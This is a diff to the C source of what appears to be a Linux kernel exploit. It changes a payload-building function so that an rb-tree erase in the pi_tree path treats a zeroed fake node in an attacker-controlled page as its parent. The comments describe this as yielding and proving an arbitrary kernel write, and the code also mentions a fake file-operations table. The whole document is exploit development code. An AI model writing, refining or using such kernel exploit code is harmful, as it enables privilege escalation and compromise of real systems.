@@ -646,6 +646,19 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   uint64_t pi_top_task = text_addr(INIT_TASK);
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
     write_pc = SLIDE_LOGGERS_0_1;
+    {
+      /* SLIDE_PARENT=fake: point the W0 pi_tree erase parent at a zeroed
+       * scratch node in our own payload page. Every collateral access the
+       * rb/augment machinery performs on the "parent" (reads at +0x10,
+       * write at +0x08, leftmost fixup walk) then lands in memory we
+       * control instead of kernel .data. The value written to boot_id
+       * becomes our page's kernel address — still a valid kernel pointer
+       * and proof of the arbitrary-write primitive. */
+      const char *pm = getenv("SLIDE_PARENT");
+      if (pm && !strcmp(pm, "fake")) {
+        write_pc = payload_base + SCRATCH_OFF + 0x100;
+      }
+    }
     write_right = 0;
     write_left = SLIDE_RANDOM_BOOT_ID_DATA;
     waiter_task = SLIDE_INIT_TASK;
@@ -712,6 +725,16 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     put64(p, LEFT_OFF + 0x00, fake_parent);
     put64(p, LEFT_OFF + 0x08, 0);
     put64(p, LEFT_OFF + 0x10, 0);
+
+    if (payload_mode == PAGE_PAYLOAD_SLIDE) {
+      /* zeroed scratch node for SLIDE_PARENT=fake: the erase parent is
+       * dereferenced as an rb_node (reads at +0x10/+0x18, write at +0x08)
+       * and walked by rb_next during the leftmost fixup — must be NULLs,
+       * not the 0x41 fill. */
+      for (size_t z = 0; z < 0x40; z += 8) {
+        put64(p, SCRATCH_OFF + 0x100 + z, 0);
+      }
+    }
 
     if (payload_mode == PAGE_PAYLOAD_FOPS) {
       put_fake_fops_table(p, FOPS_TABLE_OFF);
